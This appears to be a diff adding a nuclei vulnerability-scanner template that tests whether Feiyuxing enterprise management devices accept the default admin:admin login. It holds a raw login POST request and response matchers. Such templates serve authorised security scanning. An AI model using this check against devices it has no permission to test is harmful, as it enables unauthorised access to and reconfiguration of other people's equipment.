@@ -1,0 +1,47 @@
+id: feiyuxing-default-login
+name: Feiyuxing Enterprise-Level Management System - Default Login
+author: SleepingBag945
+severity: high
+description: Attackers can log in through admin:admin, check the system status, and configure the device.
+tags:
+- feiyuxing
+- default-login
+- iot
+- vuln
+- nuclei
+references:
+- https://github.com/wushigudan/poc/blob/main/%E9%A3%9E%E9%B1%BC%E6%98%9F%E9%BB%98%E8%AE%A4%E5%AF%86%E7%A0%81.py
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /send_order.cgi?parameter=login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    {"username":"{{username}}","password":"{{password}}"}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - admin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"msg":"ok"'
+    - '"type":'
+  - type: word
+    part: header
+    words:
+    - hash_key=
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
